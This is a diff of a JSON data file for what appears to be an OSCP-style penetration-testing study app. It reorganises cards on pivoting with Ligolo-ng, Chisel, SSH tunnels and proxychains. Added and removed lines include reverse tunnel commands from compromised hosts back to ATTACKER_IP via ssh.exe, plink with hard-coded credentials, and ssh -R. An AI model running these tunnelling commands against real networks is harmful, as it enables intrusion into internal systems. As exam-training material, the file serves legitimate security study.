@@ -20522,7 +20522,7 @@
     "step": true,
     "links": [
      [
-      "v3-ad-8",
+      "v3-pivot-0",
       "4 Pivot"
      ]
     ],
@@ -20534,7 +20534,7 @@
     "step": true,
     "links": [
      [
-      "v3-ad-8",
+      "v3-pivot-0",
       "4 Pivot"
      ],
      [
@@ -20587,112 +20587,9 @@
   ]
  },
  {
-  "id": "v3-ad-8",
-  "phase": "AD Set: 4 Pivot",
-  "title": "Pivoting with Ligolo-ng",
-  "description": "Ligolo-ng creates a tunnel through a DUAL-HOMED host (one with 2+ NICs). First find one — not every box is dual-homed. Run ipconfig/route print to check BEFORE deploying the agent. If the box has only 1 NIC on your subnet, skip it and look for another pivot host.",
-  "commands": [
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "Ligolo-ng, the whole recipe - pick your route (RDP, PowerShell or cmd rev shell, evil-winrm, creds only, Linux), upload the agent, run it, autoroute - is on the Reference card. Go there; this card only starts the proxy",
-    "links": [
-     [
-      "v3-pivot-0",
-      "Ligolo-ng — pick your route, upload, run, autoroute"
-     ]
-    ]
-   },
-   {
-    "cmd": "sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
-    "explanation": "Start the proxy and wait for the agent to call back on 11601",
-    "env": "kali"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "Ligolo-ng",
-    "url": "https://github.com/nicocha30/ligolo-ng"
-   }
-  ],
-  "guides": [
-   {
-    "label": "How to do Pivoting and Tunneling",
-    "url": "https://medium.com/@zoroya007/how-to-do-pivoting-and-tunneling-09111b2fac2c"
-   },
-   {
-    "label": "Tunnel & Pivot with Ligolo-ng",
-    "url": "https://software-sinner.medium.com/how-to-tunnel-and-pivot-networks-using-ligolo-ng-cf828e59e740"
-   }
-  ],
-  "kind": "check",
-  "objective": "Establish whether your foothold host can route you into a second subnet, and if so get Kali sending traffic through it.",
-  "env": "either",
-  "prereqs": [
-   {
-    "text": "A shell or RDP session on the candidate pivot host",
-    "need": "shell"
-   },
-   {
-    "text": "The ligolo tun interface created once per Kali boot - that is the ip tuntap command in the alternatives"
-   },
-   {
-    "text": "The agent binary on the target, by RDP drive share or over HTTP, matching the target's architecture"
-   }
-  ],
-  "expected": "ipconfig /all showing two adapters with addresses on different subnets is the green light. The proxy prints a banner and then an agent-joined line naming the host and user. ifconfig inside the proxy lists the agent's own interfaces. After the tunnel is up and the route added, ip route on Kali shows the internal range pointed at dev <iface>, and a scan through it returns real results.",
-  "interpretation": "The full order is: create the tun interface once, start the proxy, get the agent running on the target, then inside the proxy select the session, read ifconfig, bring the tunnel up, and only then add the route on Kali. Skipping the session and tunnel-up steps is the usual reason the route exists and nothing on the far side answers. Read the subnet off the agent's own ifconfig - the <net>.0/24 in the route command is a placeholder, and routing a range you guessed will blackhole your own traffic instead. The clip-prefixed commands do not run on Kali: they put a Windows command on your clipboard for right-click paste into an RDP window. Check for the second NIC before deploying anything, because an agent on a single-homed host connects perfectly and gives you nothing. One version note: older builds bring the tunnel up with start, and newer builds renamed that command, so if start is not recognised list the available commands in the proxy rather than concluding the tunnel failed. The payoff, once routed, is that every tool works normally against real internal IPs with no proxychains - which is the reason to prefer this over a SOCKS proxy whenever you can get it. The remaining Ligolo-ng commands — teardown, the alternative transports and the troubleshooting steps — are not repeated here; they are on the pivoting reference card, which is the complete treatment.\n\nRe-scan through the tunnel once it is up, and do not trust the sweep you ran before it. On one pass a follow-up scan found 1433 and 5986 open on the second member server that the all-port sweep had missed entirely - which is exactly the MSSQL path the set is built around. Start the tunnel as soon as you have local admin rather than when you need it.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Route is up and internal hosts answer through it - start scanning the new subnet. Record it in Evidence, then: Ligolo-ng — the pivot to reach for first."
-   },
-   {
-    "set": "done_none",
-    "when": "Checked and this host has a single NIC on your own subnet - it cannot pivot, COMPLETE; look for another candidate."
-   },
-   {
-    "set": "review",
-    "when": "Agent connected but nothing routes - confirm the session was selected, the tunnel was started, and the subnet in the route matches the agent's ifconfig. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "Agent will not call back, or will not run - outbound to 11601 is filtered or the binary is wrong for the architecture. Try the SOCKS alternatives."
-   }
-  ],
-  "alternatives": [],
-  "conditional": {
-   "when": "you need to reach a subnet you cannot route to, and you hold access on a host that may sit on both"
-  },
-  "install": "ligolo-ng may not be present on a stock install - check with `which ligolo-proxy`, and have both the proxy and an agent binary for the target's architecture ready before exam day rather than during it.",
-  "seeAlso": [
-   {
-    "id": "v3-pivot-0",
-    "title": "Ligolo-ng — the pivot to reach for first",
-    "why": "the full Ligolo-ng reference, including teardown and troubleshooting"
-   },
-   {
-    "id": "v3-ref-3d",
-    "title": "Double pivoting (multi-hop)",
-    "why": "a second internal subnet behind the first"
-   }
-  ],
-  "priority": 10
- },
- {
   "id": "v3-ad-9",
   "phase": "AD Set: 4 Pivot",
-  "title": "Chisel & SSH tunneling (alternatives)",
+  "title": "Chisel — SOCKS fallback",
   "description": "If Ligolo isn't available, use chisel or SSH tunnels.",
   "commands": [
    {
@@ -20705,13 +20602,15 @@
     "explanation": "Chisel client on a LINUX target, reverse SOCKS back through the connection. It opens socks5 on KALI 127.0.0.1:1080 (chisel prints \"Listening on 127.0.0.1:1080\" on the server side)"
    },
    {
-    "cmd": "grep -n '^socks' /etc/proxychains4.conf; sudo sed -i 's/^socks[45] .*/socks5 127.0.0.1 1080/' /etc/proxychains4.conf",
-    "explanation": "Point proxychains at the port your tunnel opened: 1080 for chisel R:socks and for ssh -R 1080; 9050 for ssh -D 9050 (the file default). A wrong port here looks like the tunnel being dead",
-    "env": "kali"
-   },
-   {
-    "cmd": "proxychains4 -q nxc smb '<INTERNAL_IP>'",
-    "explanation": "Run Kali tools through the proxy once proxychains4.conf points at the right port (previous step)"
+    "cmd": "",
+    "step": true,
+    "explanation": "Set /etc/proxychains4.conf to socks5 127.0.0.1 1080, then test with proxychains4 - full details on the Proxychains configuration card",
+    "links": [
+     [
+      "v3-ref-3b",
+      "Proxychains configuration"
+     ]
+    ]
    }
   ],
   "links": [
@@ -20802,44 +20701,13 @@
     "cmd": "proxychains4 -q nmap -sT -Pn --top-ports 100 '<INTERNAL_IP>'",
     "explanation": "Scan the internal host through the SOCKS tunnel: TCP connect only (-sT), no ping (-Pn), no SYN - SOCKS carries full TCP connections and nothing else. -q quiets the proxychains lines",
     "env": "kali"
-   },
-   {
-    "cmd": "ssh -D 9050 user@$IP",
-    "explanation": "Dynamic SOCKS over SSH when the target runs sshd and you have a login - opens socks5 on KALI 127.0.0.1:9050 (the proxychains default); no upload",
-    "note": "Listens on 127.0.0.1:9050, which happens to match the proxychains default.",
-    "env": "kali"
-   },
-   {
-    "cmd": "ssh -L 4445:'<INTERNAL_IP>':445 '<USER>'@$IP",
-    "explanation": "Forward one internal service to a local port, no proxychains: then nxc smb 127.0.0.1 --port 4445. A local port under 1024 (-L 445:...) needs sudo ssh",
-    "note": "The cleanest option when you want exactly one service on one internal host.",
-    "env": "kali"
-   },
-   {
-    "cmd": "ssh -o ProxyCommand='ncat --proxy-type socks5 --proxy 127.0.0.1:1080 %h %p' '<USER>'@'<INTERNAL_IP>'",
-    "explanation": "SSH through a SOCKS proxy without proxychains - useful when proxychains mangles the session",
-    "env": "kali"
-   },
-   {
-    "cmd": "sshuttle -r user@$IP $SUBNET",
-    "explanation": "Transparent routing over SSH, closest thing here to a real routed tunnel",
-    "note": "Needs Python on the pivot host and SSH credentials. No proxychains, so tools behave normally."
-   },
-   {
-    "cmd": "ssh.exe -N -R 1080 '<KALI_USER>'@ATTACKER_IP",
-    "explanation": "[WIN] Reverse dynamic SOCKS from a Windows 10+ target with the built-in OpenSSH client: opens socks5 on KALI 127.0.0.1:1080. Puts your Kali SSH password on the target - use a throwaway Kali user (sudo useradd -m pivot) and start sshd. plink has no reverse-dynamic mode: -D there opens SOCKS on the TARGET, which is useless from Kali"
-   },
-   {
-    "cmd": "plink.exe -ssh -l kali -pw kali -R 9999:127.0.0.1:9999 ATTACKER_IP",
-    "explanation": "[WIN] Reverse port forward from a legacy Windows host with no OpenSSH",
-    "note": "Needs an SSH server running on your Kali. The password is on the command line and visible in process listings on the target."
    }
   ],
   "conditional": {
    "when": "ligolo is unavailable or will not run, or the pivot is a Linux host whose SSH you can authenticate to"
   },
   "install": "chisel is not an installed package on this Kali: ~/evil/chisel (Linux, v1.10.1) and ~/evil/chisel.exe (Windows) are staged and match. Client and server versions must match. Ligolo-ng is installed and is the mentors' tool - use it first.",
-  "priority": 11,
+  "priority": 30,
   "seeAlso": null
  },
  {
@@ -20908,8 +20776,8 @@
     "why": "the searchmap card with every flag"
    },
    {
-    "id": "v3-ad-8",
-    "title": "Pivoting with Ligolo-ng",
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
     "why": "the route the scan runs through"
    },
    {
@@ -23955,7 +23823,7 @@
    {
     "set": "done_none",
     "when": "Credential sprayed across the scope: admin nowhere and WinRM nowhere - COMPLETE for execution; it is still useful for domain reads and roasting.",
-    "next": "v3-ad-8"
+    "next": "v3-pivot-0"
    },
    {
     "set": "review",
@@ -25816,7 +25684,7 @@
  },
  {
   "id": "v3-pivot-0",
-  "phase": "Reference: Pivoting & Tunneling",
+  "phase": "AD Set: 4 Pivot",
   "title": "Ligolo-ng — the pivot to reach for first",
   "description": "Ligolo-ng creates a tunnel through a DUAL-HOMED host (2+ NICs — one on your subnet, one on an internal subnet). IMPORTANT: Not every compromised host is dual-homed. Run ipconfig and route print FIRST. If the box only has 1 NIC on your subnet, it cannot pivot — find another host.",
   "commands": [
@@ -25877,7 +25745,7 @@
    }
   ],
   "expected": "The proxy prints 'Agent joined' with the pivot's hostname. After autoroute it prints 'Interface <iface> configured' and the route it added; nmap through the tunnel then shows internal hosts with open ports, each reason 'syn-ack' or 'conn-refused' rather than 'no-response'.",
-  "interpretation": "The order is: create the tun once, start the proxy, get the agent running on the pivot, then in the proxy console session, ifconfig, start, and only then add the route on Kali and verify with nmap. The first question is the one people skip: if ipconfig or ip a shows a single NIC on your own subnet, this host cannot pivot and no amount of tunnel configuration will change that — go and find a dual-homed host. Note that <net>.0/24 and every internal address on this card are literal placeholders standing in for the subnet ligolo's ifconfig showed you; they are not tokens the app substitutes, and routing the example subnet instead of the real one is the most common reason the verification scan comes back empty. When nothing is reachable, check in this order: does the route exist, was start actually run for this session, and is the routed subnet the right one. Also remember the asymmetry — you can reach in, but internal hosts have no route back to your Kali, so any reverse shell from the far side needs a ligolo listener first. Scan the far side with -sT -Pn and a short port list; a full-range scan through a tunnel is slow enough to eat an hour.",
+  "interpretation": "The order is: create the tun once, start the proxy, get the agent running on the pivot, then in the proxy console session, ifconfig, start, and only then add the route on Kali and verify with nmap. The first question is the one people skip: if ipconfig or ip a shows a single NIC on your own subnet, this host cannot pivot and no amount of tunnel configuration will change that — go and find a dual-homed host. Note that <net>.0/24 and every internal address on this card are literal placeholders standing in for the subnet ligolo's ifconfig showed you; they are not tokens the app substitutes, and routing the example subnet instead of the real one is the most common reason the verification scan comes back empty. When nothing is reachable, check in this order: does the route exist, was start actually run for this session, and is the routed subnet the right one. Also remember the asymmetry — you can reach in, but internal hosts have no route back to your Kali, so any reverse shell from the far side needs a ligolo listener first. Scan the far side with -sT -Pn and a short port list; a full-range scan through a tunnel is slow enough to eat an hour.\n\nNot taught in PEN-200. Ligolo-ng does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either. Treat it as allowed under your judgement, know the course-taught Chisel / SSH tunnels alternative in case you ever need to justify it, and do not let it be the only way you know how to pivot.",
   "decision": [
    {
     "set": "done_find",
@@ -26154,20 +26022,16 @@
   ],
   "seeAlso": [
    {
-    "id": "v3-ad-8",
-    "title": "Pivoting with Ligolo-ng",
-    "why": "the short version, in the AD lateral-movement flow"
-   },
-   {
     "id": "v4-tool-markkit",
     "label": "marktunnel"
    }
   ],
-  "workflow": true
+  "workflow": true,
+  "priority": 10
  },
  {
   "id": "v3-ref-3b",
-  "phase": "Reference: Pivoting & Tunneling",
+  "phase": "AD Set: 4 Pivot",
   "title": "Proxychains configuration",
   "description": "Proxychains routes tools through SOCKS proxies for pivoting. Essential for running tools against internal networks you've tunneled into.",
   "commands": [
@@ -26230,11 +26094,12 @@
     "explanation": "WinRM shell on an internal host through the proxy"
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 20
  },
  {
   "id": "v3-ref-3c",
-  "phase": "Reference: Pivoting & Tunneling",
+  "phase": "AD Set: 4 Pivot",
   "title": "SSH reverse tunneling",
   "description": "SSH -R opens ports on your attacker that forward through the compromised host to internal targets. Useful when you have SSH access on the pivot.",
   "commands": [
@@ -26287,13 +26152,45 @@
     "cmd": "ssh -N -f -R 9050 user@ATTACKER_IP",
     "explanation": "Same tunnel with no shell and backgrounded, once you know it works",
     "note": "Backgrounding hides the errors. Run it in the foreground once first, confirm the forward, then background it."
+   },
+   {
+    "cmd": "ssh -D 9050 user@$IP",
+    "explanation": "Dynamic SOCKS over SSH when the target runs sshd and you have a login - opens socks5 on KALI 127.0.0.1:9050 (the proxychains default); no upload",
+    "note": "Listens on 127.0.0.1:9050, which happens to match the proxychains default.",
+    "env": "kali"
+   },
+   {
+    "cmd": "ssh -L 4445:'<INTERNAL_IP>':445 '<USER>'@$IP",
+    "explanation": "Forward one internal service to a local port, no proxychains: then nxc smb 127.0.0.1 --port 4445. A local port under 1024 (-L 445:...) needs sudo ssh",
+    "note": "The cleanest option when you want exactly one service on one internal host.",
+    "env": "kali"
+   },
+   {
+    "cmd": "ssh -o ProxyCommand='ncat --proxy-type socks5 --proxy 127.0.0.1:1080 %h %p' '<USER>'@'<INTERNAL_IP>'",
+    "explanation": "SSH through a SOCKS proxy without proxychains - useful when proxychains mangles the session",
+    "env": "kali"
+   },
+   {
+    "cmd": "sshuttle -r user@$IP $SUBNET",
+    "explanation": "Transparent routing over SSH, closest thing here to a real routed tunnel",
+    "note": "Needs Python on the pivot host and SSH credentials. No proxychains, so tools behave normally."
+   },
+   {
+    "cmd": "ssh.exe -N -R 1080 '<KALI_USER>'@ATTACKER_IP",
+    "explanation": "[WIN] Reverse dynamic SOCKS from a Windows 10+ target with the built-in OpenSSH client: opens socks5 on KALI 127.0.0.1:1080. Puts your Kali SSH password on the target - use a throwaway Kali user (sudo useradd -m pivot) and start sshd. plink has no reverse-dynamic mode: -D there opens SOCKS on the TARGET, which is useless from Kali"
+   },
+   {
+    "cmd": "plink.exe -ssh -l kali -pw kali -R 9999:127.0.0.1:9999 ATTACKER_IP",
+    "explanation": "[WIN] Reverse port forward from a legacy Windows host with no OpenSSH",
+    "note": "Needs an SSH server running on your Kali. The password is on the command line and visible in process listings on the target."
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 40
  },
  {
   "id": "v3-ref-3d",
-  "phase": "Reference: Pivoting & Tunneling",
+  "phase": "AD Set: 4 Pivot",
   "title": "Double pivoting (multi-hop)",
   "description": "When the target network has multiple segments, chain tunnels to reach deeper networks. Ligolo and SSH both support multi-hop.",
   "commands": [
@@ -26364,11 +26261,12 @@
     "note": "Needs credentials on both hops and SSH open on both. It forwards your SSH session only, not other tools."
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 50
  },
  {
   "id": "v3-ref-3e",
-  "phase": "Reference: Pivoting & Tunneling",
+  "phase": "AD Set: 4 Pivot",
   "title": "socat relay & port forwarding",
   "description": "socat is a versatile single binary for simple port forwards when you don't need a full tunnel.",
   "commands": [
@@ -26423,11 +26321,12 @@
     "explanation": "Relay RDP, then point xfreerdp at the relay. reuseaddr lets you restart it without waiting for the socket to clear"
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 60
  },
  {
   "id": "v3-ref-3f",
-  "phase": "Reference: Pivoting & Tunneling",
+  "phase": "AD Set: 4 Pivot",
   "title": "netsh portproxy — native Windows port forward (no upload)",
   "description": "Windows-native TCP forwarder: turn a compromised Windows host into a relay WITHOUT uploading any tool. Perfect when you have command exec on a Windows box and need to reach a single service on a host only IT can talk to — e.g. a DB bound to the internal subnet, or one whose firewall / ACL / DB-GRANT only allows that host. The forwarded connection originates from the pivot host's IP, so it passes host-based allow-lists that reject your Kali directly. Needs local admin (for the firewall rule) and the IP Helper service (iphlpsvc, on by default).",
   "commands": [
@@ -26491,7 +26390,8 @@
     "note": "Removes every rule including any that were already there before you arrived."
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 70
  },
  {
   "id": "v3-ref-4",
